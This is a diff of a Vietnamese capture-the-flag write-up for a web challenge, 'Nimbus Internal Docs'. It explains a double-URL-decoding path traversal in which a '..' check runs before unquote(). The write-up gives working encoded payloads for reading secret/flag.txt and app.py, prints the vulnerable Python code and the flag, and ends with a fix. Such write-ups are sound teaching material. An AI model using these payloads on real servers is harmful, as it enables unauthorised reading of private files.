@@ -1,52 +1,44 @@
 # Nimbus Internal Docs Write-up
 
-## Thông tin challenge
+## Thong tin challenge
 
-- Tên bài: `Nimbus Internal Docs - Kiểm tra kho tài liệu`
-- Loại: Web
-- Flag format: `FCTF{...}`
-- Mục tiêu: đọc được tài liệu nội bộ không dành cho người dùng thường và thu thập flag từ service đang chạy.
+- Ten bai: `Nimbus Internal Docs - Kiem tra kho tai lieu`
+- Loai: Web
+- Muc tieu: doc duoc tai lieu noi bo va lay flag tu service dang chay
+- Flag: `FCTF{double_decode_path_traversal_3of5}`
 
-## 1. Quan sát bề mặt tấn công
+## Tong quan lo hong
 
-Từ đề bài và giao diện web, challenge cho sẵn các endpoint:
+Challenge bi loi path traversal do `double decode`.
 
-- `GET /` - Trang chủ tài liệu
-- `GET /kb/<slug>` - Xem bài viết theo slug
-- `GET /support/tool?asset=<asset_key>` - Giao diện preview cho bộ phận hỗ trợ
-- `GET /support/raw?asset=<asset_key>` - Trả nội dung thuần văn bản
+Ung dung kiem tra input `asset` truoc khi decode URL, nhung lai `unquote()` gia tri nay sau do roi moi mo file. Vi vay ta co the gui payload double-encoded de vuot qua bo loc, sau cung bien thanh `../secret/flag.txt` o buoc su dung thuc te.
 
-Trang `Support Attachment Preview` có gợi ý quan trọng:
+## Step 1. Khao sat giao dien va endpoint
 
-- Chỉ chấp nhận `relative asset key`
-- Client cũ có thể gửi `URL-encoded values`
-- Có chế độ tương thích `legacy URL-encoded asset keys`
+Tu de bai va giao dien web, ta co cac endpoint:
 
-Ngoài ra bài `Billing Service Release Note` còn nhắc:
+- `GET /`
+- `GET /kb/<slug>`
+- `GET /support/tool?asset=<asset_key>`
+- `GET /support/raw?asset=<asset_key>`
 
-- `Migrated old archive connector to support legacy URL-encoded asset keys`
-- `Security hardening review is still pending for legacy decode compatibility mode`
+Trang `Support Attachment Preview` cho biet:
 
-Điều này gợi ý rất mạnh đến lỗi xử lý path sau khi decode URL.
+- chi chap nhan `relative asset key`
+- ho tro `legacy URL-encoded values`
 
-## 2. Phỏng đoán lỗ hổng
+Bai `Billing Service Release Note` co dong:
 
-Đề bài nói:
+```text
+Migrated old archive connector to support legacy URL-encoded asset keys.
+Security hardening review is still pending for legacy decode compatibility mode.
+```
 
-- kiểm tra ban đầu đã đủ chặt
-- nhưng vẫn có thể có chênh lệch giữa lúc kiểm tra và lúc sử dụng
+Day la dau hieu rat ro rang cho mot bug lien quan toi URL decode va path handling.
 
-Đây là mô tả rất điển hình của `TOCTOU / check-use mismatch` trong xử lý đường dẫn:
+## Step 2. Thu path traversal thong thuong
 
-1. server kiểm tra chuỗi thô `asset`
-2. sau đó server decode chuỗi
-3. cuối cùng mới ghép path và mở file
-
-Nếu server kiểm tra trước khi decode, thì chuỗi double-encoded có thể vượt qua kiểm tra rồi mới biến thành `../` ở bước sử dụng thực tế.
-
-## 3. Thử path traversal thông thường
-
-Các payload trực tiếp như:
+Thu cac payload co ban:
 
 ```text
 ../flag.txt
@@ -54,145 +46,201 @@ Các payload trực tiếp như:
 kb/../../flag.txt
 ```
 
-đều bị chặn với thông báo:
+Ket qua deu bi chan:
 
 ```text
 blocked by path policy
 ```
 
-Như vậy app thực sự có kiểm tra `..`, nhưng mới chỉ kiểm tra ở dữ liệu đầu vào ban đầu.
+Nghia la server co kiem tra `..`, nhung chua chac da kiem tra dung thoi diem.
 
-## 4. Bypass bằng double URL encoding
+## Step 3. Thu bypass bang double URL encoding
 
-Ta thử payload:
+Payload khai thac:
 
 ```text
 %252e%252e%252fsecret%252fflag.txt
 ```
 
-Giải thích:
-
-- `%25` là ký tự `%`
-- nên `%252e` sẽ thành `%2e` sau lần decode đầu
-- rồi `%2e` mới thành `.` sau lần decode tiếp theo
-
-Luồng biến đổi:
+Qua trinh bien doi:
 
 ```text
-Input gửi đi:
+Input ban dau:
 %252e%252e%252fsecret%252fflag.txt
 
-Sau lần decode đầu tiên ở layer request:
+Sau lan decode thu nhat:
 %2e%2e%2fsecret%2fflag.txt
 
-Bước check:
-không chứa chuỗi ".." nên được phép
-
-Sau lần decode tiếp theo trong ứng dụng:
+Sau lan decode thu hai:
 ../secret/flag.txt
 ```
 
-Nếu thư mục public là `/app/public`, thì:
+Y nghia:
+
+- bo loc kiem tra tren gia tri chua decode het, nen khong thay chuoi `..`
+- den luc `unquote()` trong app chay, payload moi bien thanh path traversal that su
+
+Neu file dang doc nam duoi `PUBLIC_DIR = /app/public`, thi:
 
 ```text
 ../secret/flag.txt
 ```
 
-sẽ trỏ tới:
+se tro thanh:
 
 ```text
 /app/secret/flag.txt
 ```
 
-## 5. Xác nhận bằng đọc source code
+## Step 4. Xac nhan bang cach doc source code
 
-Sau khi khai thác traversal, có thể đọc được source ứng dụng, ví dụ:
+Sau khi co path traversal, co the doc source cua app. Vi du:
 
 ```text
-asset=%252e%252e%252fapp.py
+/support/tool?asset=%252e%252e%252fapp.py
 ```
 
-Nội dung quan trọng trong `app.py`:
+Doan code quan trong:
 
 ```python
 def render_asset_preview(raw_asset: str) -> tuple[int, str]:
-    # Business rule: legacy sync client sends URL-encoded relative asset keys.
     if raw_asset.startswith("/") or ".." in raw_asset:
         return 403, "blocked by path policy"
 
     decoded_asset = unquote(raw_asset)
     target_path = os.path.join(PUBLIC_DIR, decoded_asset)
 
-    try:
-        with open(target_path, "r", encoding="utf-8") as handle:
-            return 200, handle.read()
+    with open(target_path, "r", encoding="utf-8") as handle:
+        return 200, handle.read()
 ```
 
-Điểm lỗi nằm ở đây:
+Phan tich:
 
-1. `raw_asset` bị kiểm tra trước
-2. `unquote(raw_asset)` được gọi sau đó
-3. path đã decode mới được đem đi `open(...)`
+1. `raw_asset` duoc check truoc
+2. `decoded_asset = unquote(raw_asset)` duoc thuc hien sau
+3. file duoc mo tu gia tri da decode
 
-Đây chính là lỗi `double decode path traversal`.
+Day chinh la loi `check-use mismatch`:
 
-## 6. Lấy flag
+- check mot gia tri
+- nhung lai su dung mot gia tri khac sau khi decode
 
-Payload cuối cùng:
+## Step 5. Xac dinh vi tri file flag
+
+Sau khi da doc duoc source, co the tiep tuc traverse cac file noi bo. Trong challenge nay, file flag nam tai:
+
+```text
+../secret/flag.txt
+```
+
+Payload cuoi cung:
 
 ```text
 /support/tool?asset=%252e%252e%252fsecret%252fflag.txt
 ```
 
-Server trả về:
+Ket qua:
 
 ```text
 FCTF{double_decode_path_traversal_3of5}
 ```
 
-## 7. Flag
+## Step 6. Script khai thac
 
-```text
-FCTF{double_decode_path_traversal_3of5}
-```
-
-## 8. Script khai thác
-
-File exploit nằm tại:
+Script da duoc viet tai:
 
 - [solve.py](</d:/ctf/iahn/Nimbus Internal Docs/solve.py>)
 
-Chạy:
+Script log ro tung buoc:
+
+1. parse gateway
+2. giai thich double decode
+3. bootstrap session qua gateway
+4. gui payload traversal
+5. parse preview va lay flag
+
+Chay script:
 
 ```powershell
 cd "d:\ctf\iahn\Nimbus Internal Docs"
 python solve.py
 ```
 
-Hoặc thay gateway mới:
+Neu token thay doi:
 
 ```powershell
 python solve.py --gateway "gateway.sanchoi.iahn.hanoi.vn:30038?fctftoken=..."
 ```
 
-## 9. Cách sửa lỗi
+## Step 7. Tai sao `/support/raw` va `/support/tool` deu dinh?
 
-Phía server nên:
+Ca hai endpoint deu goi chung:
 
-1. decode dữ liệu đúng đúng một lần rồi mới kiểm tra
-2. chuẩn hóa path bằng `os.path.normpath`
-3. dùng đường dẫn tuyệt đối và xác minh file cuối cùng vẫn nằm trong thư mục cho phép
-4. từ chối mọi path có thể thoát khỏi `PUBLIC_DIR`
+```python
+render_asset_preview(asset)
+```
 
-Ví dụ hướng sửa an toàn:
+Nen ve ban chat, bug nam trong ham xu ly file chung. Su khac nhau chi la cach hien thi ket qua:
+
+- `/support/raw` tra plain text
+- `/support/tool` render qua HTML template
+
+## Step 8. Nguyen nhan goc re
+
+Van de khong phai chi la co `..` hay khong, ma la thu tu xu ly:
+
+- kiem tra input tho
+- decode sau
+- mo file tu du lieu da decode
+
+Khi he thong ho tro legacy encoded input, kieu check nhu:
+
+```python
+".." in raw_asset
+```
+
+la khong du.
+
+## Step 9. Cach fix
+
+Huong fix an toan:
+
+1. decode dung mot lan
+2. normalize path
+3. doi sang absolute path
+4. xac minh path cuoi cung van nam trong thu muc cho phep
+
+Vi du:
 
 ```python
 decoded_asset = unquote(raw_asset)
 normalized = os.path.normpath(decoded_asset)
 target_path = os.path.abspath(os.path.join(PUBLIC_DIR, normalized))
+public_root = os.path.abspath(PUBLIC_DIR)
 
-if not target_path.startswith(os.path.abspath(PUBLIC_DIR) + os.sep):
+if not target_path.startswith(public_root + os.sep):
     abort(403)
 ```
 
-Chỉ kiểm tra chuỗi `".." in input"` là không đủ, đặc biệt khi hệ thống còn hỗ trợ URL decoding cho dữ liệu cũ.
+Ngoai ra:
+
+- nen tu choi duong dan tuyet doi
+- nen tu choi separator la bien the la
+- khong nen dua vao blacklist don gian nhu `".." in input"`
+
+## Ket luan
+
+Day la mot bai path traversal kha dien hinh, nhung co them twist la `double URL decoding`.
+
+Y tuong quan trong nhat:
+
+1. nhin clue `legacy URL-encoded values`
+2. nghi den check-truoc-decode-sau
+3. dung payload double-encoded de vuot qua bo loc
+4. doc file noi bo va lay flag
+
+Flag cuoi cung:
+
+```text
+FCTF{double_decode_path_traversal_3of5}
+```
